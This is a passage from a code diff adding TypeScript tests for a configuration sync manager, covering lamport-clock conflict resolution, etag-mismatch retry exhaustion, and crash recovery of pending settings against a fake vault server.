+    expect((adapter.settings.appearance as Record<string, unknown>).theme).toBe('light')
+
+    // Persisted baseline must still reflect the applied local value ('light') with pendingUpload.
+    const stateAfterExhaust = JSON.parse(await readFile(join(dir, 'state.json'), 'utf8')) as {
+      lamport: number
+      settingsGroups: Record<
+        string,
+        {
+          pendingUpload?: boolean
+          fields: Record<string, { value: unknown; lamport: number }>
+        }
+      >
+    }
+    expect(stateAfterExhaust.settingsGroups.appearance?.fields['appearance.theme']?.value).toBe(
+      'light',
+    )
+    expect(stateAfterExhaust.settingsGroups.appearance?.pendingUpload).toBe(true)
+    expect(
+      stateAfterExhaust.settingsGroups.appearance?.fields['appearance.theme']?.lamport,
+    ).toBeLessThan(11)
+
+    // Next sync round with zero user edits (also simulating a fresh process restart):
+    // must NOT mint light@15 or overwrite remote dark@14, and must converge cleanly to dark@14.
+    skipList = false
+    trackPutCalls = true
+    const restarted = makeManager()
+    const round2 = await restarted.sync()
+    expect(round2.status).toBe('ok')
+    expect(putCallsAfterExhaust).toBe(0)
+    expect((adapter.settings.appearance as Record<string, unknown>).theme).toBe('dark')
+
+    const remoteAfterRound2 = await readRemoteAppearance(masterKey)
+    expect(remoteAfterRound2.fields['appearance.theme']?.value).toBe('dark')
+    expect(remoteAfterRound2.fields['appearance.theme']?.lamport).toBe(14)
+
+    // Even if list() still misses the remote update on the retry round after exhaustion,
+    // pushSettingsGroup must merge dark@14 over light without minting light@15.
+    ;(adapter.settings.appearance as Record<string, unknown>).theme = 'light'
+    forcedConflicts = [21, 22, 23, 24]
+    skipList = true
+    trackPutCalls = false
+    const round3 = await restarted.sync()
+    expect(round3.status).toBe('error')
+    expect((adapter.settings.appearance as Record<string, unknown>).theme).toBe('light')
+
+    const round4 = await restarted.sync()
+    expect(round4.status).toBe('ok')
+    expect((adapter.settings.appearance as Record<string, unknown>).theme).toBe('dark')
+    const remoteAfterRound4 = await readRemoteAppearance(masterKey)
+    expect(remoteAfterRound4.fields['appearance.theme']?.value).toBe('dark')
+    expect(remoteAfterRound4.fields['appearance.theme']?.lamport).toBe(24)
+
+    // After remote winner 'dark' has landed locally, a genuine user edit must upload cleanly.
+    skipList = false
+    ;(adapter.settings.appearance as Record<string, unknown>).theme = 'light'
+    const round5 = await restarted.sync()
+    expect(round5.status).toBe('ok')
+    expect(round5.pushed).toBe(1)
+    expect((adapter.settings.appearance as Record<string, unknown>).theme).toBe('light')
+    const remoteAfterEdit = await readRemoteAppearance(masterKey)
+    expect(remoteAfterEdit.fields['appearance.theme']?.value).toBe('light')
+    expect(remoteAfterEdit.fields['appearance.theme']?.lamport).toBeGreaterThan(24)
+  })
+
+  it('persists pending settings remote winners when local apply fails after push and replays before reconciliation across restarts (#7465)', async () => {
+    const dir = await makeTempDir('kettu-sync-7465-apply-fail-')
+    const vault = new FakeSyncVaultServer('kettu-cloud')
+    const keyStore = new InMemorySyncKeyStore()
+    const baseAdapter = new InMemoryHostAdapter()
+    baseAdapter.settings = { appearance: { theme: 'light', zoom: 1 } }
+    let clock = 1_703_000_000_000
+
+    let failSettingsApplyCount = 0
+    const adapter: LocalSyncAdapter = {
+      readLocalInput: () => baseAdapter.readLocalInput(),
+      applyRemoteChanges: async (batch) => {
+        if (Object.keys(batch.settings).length > 0 && failSettingsApplyCount > 0) {
+          failSettingsApplyCount -= 1
+          throw new Error('simulated settings store write failure')
+        }
+        return baseAdapter.applyRemoteChanges(batch)
+      },
+      restoreBackupState: (snapshot) => baseAdapter.restoreBackupState(snapshot),
+    }
+
+    let skipListOnce = false
+    let settingsPutCount = 0
+    const interceptedBackend: SyncStorageBackend = {
+      id: vault.id,
+      status: () => vault.status(),
+      list: async (params) => {
+        if (skipListOnce) {
+          skipListOnce = false
+          return {
+            vaultGeneration: vault.vaultGeneration,
+            nextCursor: params?.since ?? 0,
+            items: [],
+          }
+        }
+        return vault.list(params)
+      },
+      get: (domain, itemId) => vault.get(domain, itemId),
+      put: async (params) => {
+        if (params.domain === 'settings') settingsPutCount += 1
+        return vault.put(params)
+      },
+      delete: (params) => vault.delete(params),
+      reset: () => vault.reset(),
+    }
+
+    const makeManager = () =>
+      new ConfigSyncManager({
+        accountId: 'acc-7465-apply',
+        deviceId: 'dev-local',
+        dataDir: dir,
+        keyStore,
+        backend: interceptedBackend,
+        adapter,
+        enabledDomains: ['settings'],
+        now: () => (clock += 100),
+      })
+
+    const readRemoteAppearance = async (masterKey: Uint8Array) => {
+      const wireId = encodeSyncItemId('appearance')
+      const raw = await vault.get('settings', wireId)
+      expect(raw).not.toBeNull()
+      expect(raw && !raw.deleted).toBe(true)
+      return decryptSyncJson<{
+        kind: 'settings_group'
+        groupId: string
+        fields: Record<
+          string,
+          { value: unknown; lamport: number; updatedAt: number; deviceId: string }
+        >
+      }>({
+        masterKey,
+        accountId: 'acc-7465-apply',
+        domain: 'settings',
+        schemaVersion: (raw as Exclude<SyncRemoteGetResult, null | { deleted: true }>)
+          .schemaVersion,
+        itemId: wireId,
+        ciphertext: (raw as Exclude<SyncRemoteGetResult, null | { deleted: true }>).ciphertext,
+      })
+    }
+
+    const writeRemoteAppearance = async (
+      masterKey: Uint8Array,
+      theme: string,
+      themeLamport: number,
+      zoom = 1,
+      zoomLamport = 1,
+    ) => {
+      const wireId = encodeSyncItemId('appearance')
+      const existing = vault.store.get(`settings\0${wireId}`)
+      const encrypted = encryptSyncJson({
+        masterKey,
+        accountId: 'acc-7465-apply',
+        domain: 'settings',
+        schemaVersion: CONFIG_SYNC_SCHEMA_VERSION,
+        itemId: wireId,
+        vaultGeneration: vault.vaultGeneration,
+        payload: {
+          kind: 'settings_group',
+          groupId: 'appearance',
+          fields: {
+            'appearance.theme': {
+              value: theme,
+              lamport: themeLamport,
+              updatedAt: clock + 50,
+              deviceId: 'dev-remote',
+            },
+            'appearance.zoom': {
+              value: zoom,
+              lamport: zoomLamport,
+              updatedAt: clock + 10,
+              deviceId: 'dev-remote',
+            },
+          },
+        },
+      })
+      const putRes = await vault.put({
+        domain: 'settings',
+        itemId: wireId,
+        schemaVersion: CONFIG_SYNC_SCHEMA_VERSION,
+        vaultGeneration: vault.vaultGeneration,
+        ciphertext: encrypted.ciphertext,
+        ...(existing ? { ifMatch: existing.etag } : { ifNoneMatch: '*' as const }),
+        deviceId: 'dev-remote',
+      })
+      expect(putRes.ok).toBe(true)
+    }
+
+    const manager = makeManager()
+    await manager.initializeNewKey()
+    const masterKey = (await keyStore.loadKey('acc-7465-apply'))!.masterKey
+    expect((await manager.sync()).status).toBe('ok')
+
+    // 1. Remote changes theme -> dark@11 while local edits zoom -> 1.25.
+    //    Push hits 412, merges { theme: dark@11, zoom: 1.25 }, PUT succeeds, then local apply throws.
+    await writeRemoteAppearance(masterKey, 'dark', 11, 1, 1)
+    ;(baseAdapter.settings.appearance as Record<string, unknown>).zoom = 1.25
+    skipListOnce = true
+    failSettingsApplyCount = 1
+
+    const failedApplyRound = await manager.sync()
+    expect(failedApplyRound.status).toBe('error')
+    expect(failedApplyRound.pushed).toBe(1)
+    expect((baseAdapter.settings.appearance as Record<string, unknown>).theme).toBe('light')
+
+    // Verify durable state kept applied baseline ('light') and persisted pendingApplyFields ('dark').
+    const stateAfterApplyFail = JSON.parse(await readFile(join(dir, 'state.json'), 'utf8')) as {
+      settingsGroups: Record<
+        string,
+        {
+          pendingUpload?: boolean
+          pendingApplyFields?: Record<string, { value: unknown; lamport: number }>
+          fields: Record<string, { value: unknown; lamport: number }>
+        }
+      >
+    }
+    expect(stateAfterApplyFail.settingsGroups.appearance?.fields['appearance.theme']?.value).toBe(
+      'light',
+    )
+    expect(stateAfterApplyFail.settingsGroups.appearance?.fields['appearance.zoom']?.value).toBe(
+      1.25,
+    )
+    expect(
+      stateAfterApplyFail.settingsGroups.appearance?.pendingApplyFields?.['appearance.theme']
+        ?.value,
+    ).toBe('dark')
+    expect(
+      stateAfterApplyFail.settingsGroups.appearance?.pendingApplyFields?.['appearance.theme']
+        ?.lamport,
+    ).toBe(11)
+    expect(stateAfterApplyFail.settingsGroups.appearance?.pendingUpload).toBeUndefined()
+
+    // 2. If apply keeps failing on the next round, reconciliation must still NOT upload stale 'light'.
+    settingsPutCount = 0
+    failSettingsApplyCount = 1
+    const stillFailingRound = await manager.sync()
+    expect(stillFailingRound.status).toBe('error')
+    expect(settingsPutCount).toBe(0)
+    expect((baseAdapter.settings.appearance as Record<string, unknown>).theme).toBe('light')
+
+    // 3. Process restarts and local adapter recovers -> pendingApplyFields replays BEFORE
+    //    reconciliation, applies 'dark', clears pendingApplyFields, and performs zero PUTs.
+    const restarted = makeManager()
+    const recoveredRound = await restarted.sync()
+    expect(recoveredRound.status).toBe('ok')
+    expect(settingsPutCount).toBe(0)
+    expect((baseAdapter.settings.appearance as Record<string, unknown>).theme).toBe('dark')
+    expect((baseAdapter.settings.appearance as Record<string, unknown>).zoom).toBe(1.25)
+
+    const stateAfterRecover = JSON.parse(await readFile(join(dir, 'state.json'), 'utf8')) as {
+      settingsGroups: Record<
+        string,
+        {
+          pendingApplyFields?: Record<string, unknown>
+          fields: Record<string, { value: unknown; lamport: number }>
+        }
+      >
+    }
+    expect(stateAfterRecover.settingsGroups.appearance?.pendingApplyFields).toBeUndefined()
+    expect(stateAfterRecover.settingsGroups.appearance?.fields['appearance.theme']?.value).toBe(
+      'dark',
+    )
+    expect(stateAfterRecover.settingsGroups.appearance?.fields['appearance.theme']?.lamport).toBe(
+      11,
+    )
+
+    const remoteAfterRecover = await readRemoteAppearance(masterKey)
+    expect(remoteAfterRecover.fields['appearance.theme']?.value).toBe('dark')
+    expect(remoteAfterRecover.fields['appearance.theme']?.lamport).toBe(11)
+    expect(remoteAfterRecover.fields['appearance.zoom']?.value).toBe(1.25)
+
+    // 4. Genuine user edit made while a remote winner is still pending apply must NOT be clobbered
+    //    and must upload with a higher lamport clock.
+    await writeRemoteAppearance(masterKey, 'light', 20, 1.25, 2)
+    ;(baseAdapter.settings.appearance as Record<string, unknown>).zoom = 1.5
+    skipListOnce = true
+    failSettingsApplyCount = 1
+    const failBeforeUserEdit = await restarted.sync()
+    expect(failBeforeUserEdit.status).toBe('error')
+    expect((baseAdapter.settings.appearance as Record<string, unknown>).theme).toBe('dark')
+
+    // User genuinely edits theme -> 'system' before the recovery sync runs.
+    ;(baseAdapter.settings.appearance as Record<string, unknown>).theme = 'system'
+    const userEditRound = await restarted.sync()
+    expect(userEditRound.status).toBe('ok')
+    expect(userEditRound.pushed).toBe(1)
+    expect((baseAdapter.settings.appearance as Record<string, unknown>).theme).toBe('system')
+
+    const remoteAfterUserEdit = await readRemoteAppearance(masterKey)
+    expect(remoteAfterUserEdit.fields['appearance.theme']?.value).toBe('system')
+    expect(remoteAfterUserEdit.fields['appearance.theme']?.lamport).toBeGreaterThan(20)
+
+    // 5. Crash between applyRemoteChanges succeeding and saveState completing:
+    //    local adapter already holds the pending winner while state.json still lists pendingApplyFields.
+    const stateBeforeCrash = JSON.parse(await readFile(join(dir, 'state.json'), 'utf8')) as {
+      lamport: number
+      settingsGroups: Record<
+        string,
+        {
+          pendingApplyFields?: Record<
+            string,
+            { value: unknown; lamport: number; updatedAt: number; deviceId: string }
+          >
+          fields: Record<
+            string,
+            { value: unknown; lamport: number; updatedAt: number; deviceId: string }
+          >
+        }
+      >
+    }
+    const remoteThemeRecord = remoteAfterUserEdit.fields['appearance.theme']!
+    stateBeforeCrash.settingsGroups.appearance!.fields['appearance.theme'] = {
+      value: 'light',
+      lamport: 1,
+      updatedAt: clock,
+      deviceId: 'dev-local',
+    }
+    stateBeforeCrash.settingsGroups.appearance!.pendingApplyFields = {
+      'appearance.theme': structuredClone(remoteThemeRecord),
+    }
+    await writeFile(
+      join(dir, 'state.json'),
+      `${JSON.stringify(stateBeforeCrash, null, 2)}\n`,
+      'utf8',
+    )
+
+    settingsPutCount = 0
+    const appliedBatchesBeforeCrashRecover = baseAdapter.appliedBatches.length
+    const crashedRestart = makeManager()
+    const crashRecoverRes = await crashedRestart.sync()
+    expect(crashRecoverRes.status).toBe('ok')
+    expect(settingsPutCount).toBe(0)
+    expect(baseAdapter.appliedBatches.length).toBe(appliedBatchesBeforeCrashRecover)
+    expect((baseAdapter.settings.appearance as Record<string, unknown>).theme).toBe('system')
+
+    const stateAfterCrashRecover = JSON.parse(await readFile(join(dir, 'state.json'), 'utf8')) as {
+      settingsGroups: Record<
+        string,
+        {
+          pendingApplyFields?: Record<string, unknown>
+          fields: Record<string, { value: unknown; lamport: number }>
+        }
+      >
+    }
+    expect(stateAfterCrashRecover.settingsGroups.appearance?.pendingApplyFields).toBeUndefined()
+    expect(
+      stateAfterCrashRecover.settingsGroups.appearance?.fields['appearance.theme']?.value,
+    ).toBe('system')
+    expect(
+      stateAfterCrashRecover.settingsGroups.appearance?.fields['appearance.theme']?.lamport,
+    ).toBe(remoteThemeRecord.lamport)
+  })
+
+  it('returns retryable error and preserves baseline on collection item etag_mismatch retry exhaustion (#7465)', async () => {
+    const dir = await makeTempDir('kettu-sync-7465-item-exhaust-')
+    const vault = new FakeSyncVaultServer('kettu-cloud')
+    const keyStore = new InMemorySyncKeyStore()
+    const adapter = new InMemoryHostAdapter()
+    adapter.commandsRoles.set('command:ship', {
+      id: 'ship',
+      kind: 'command',
+      name: 'ship',
+      content: 'v1',
+    })
+    let clock = 1_704_000_000_000
+
+    let remainingForced412 = 0
+    const interceptedBackend: SyncStorageBackend = {
+      id: vault.id,
+      status: () => vault.status(),
+      list: (params) => vault.list(params),
+      get: (domain, itemId) => vault.get(domain, itemId),
+      put: async (params) => {
+        if (params.domain === 'commands-roles' && remainingForced412 > 0) {
+          remainingForced412 -= 1
+          const existing = vault.store.get(`commands-roles\0${params.itemId}`)
+          return {
+            ok: false,
+            reason: 'etag_mismatch',
+            currentEtag: existing?.etag ?? null,
+          }
+        }
+        return vault.put(params)
+      },
+      delete: (params) => vault.delete(params),
+      reset: () => vault.reset(),
+    }
+
+    const manager = new ConfigSyncManager({
+      accountId: 'acc-7465-item',
+      deviceId: 'dev-local',
+      dataDir: dir,
+      keyStore,
+      backend: interceptedBackend,
+      adapter,
+      enabledDomains: ['commands-roles'],
+      now: () => (clock += 100),
+    })
+    await manager.initializeNewKey()
+    expect((await manager.sync()).status).toBe('ok')
+
+    const initialState = JSON.parse(await readFile(join(dir, 'state.json'), 'utf8')) as {
+      items: Record<string, { etag: string | null; record: { baseChecksum: string | null } }>
+    }
+    const initialEtag = initialState.items['commands-roles\0command:ship']?.etag
+    const initialBaseChecksum =
+      initialState.items['commands-roles\0command:ship']?.record.baseChecksum
+
+    adapter.commandsRoles.set('command:ship', {
+      id: 'ship',
+      kind: 'command',
+      name: 'ship',
+      content: 'v2-local',
+    })
+    remainingForced412 = 4
+
+    const exhaustedRes = await manager.sync()
+    expect(remainingForced412).toBe(0)
+    expect(exhaustedRes.status).toBe('error')
+    expect(exhaustedRes.pushed).toBe(0)
+
+    const stateAfterExhaust = JSON.parse(await readFile(join(dir, 'state.json'), 'utf8')) as {
+      items: Record<
+        string,
+        {
+          etag: string | null
+          pendingUpload?: boolean
+          record: { baseChecksum: string | null }
+        }
+      >
+    }
+    const persistedItem = stateAfterExhaust.items['commands-roles\0command:ship']
+    expect(persistedItem?.etag).toBe(initialEtag)
+    expect(persistedItem?.pendingUpload).toBe(true)
+    expect(persistedItem?.record.baseChecksum).toBe(initialBaseChecksum)
+
+    // Next sync succeeds cleanly and pushes v2-local.
+    const retryRes = await manager.sync()
+    expect(retryRes.status).toBe('ok')
+    expect(retryRes.pushed).toBe(1)
   })
 })
